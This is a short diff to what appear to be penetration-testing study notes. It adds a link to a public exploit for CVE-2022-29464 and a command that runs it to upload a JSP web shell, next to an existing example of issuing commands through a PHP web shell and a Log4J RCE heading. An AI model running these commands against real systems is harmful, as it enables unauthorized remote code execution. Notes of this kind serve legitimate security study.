@@ -88,6 +88,9 @@ Then try to run commands like this
 `http://target.com/shell.php?cmd=ls`
 
 
+OSCP Like: 
+https://github.com/hakivvi/CVE-2022-29464
+python exploit.py https://domain:port/ shell.jsp
 
 # Log4J
 RCE Vulnerability
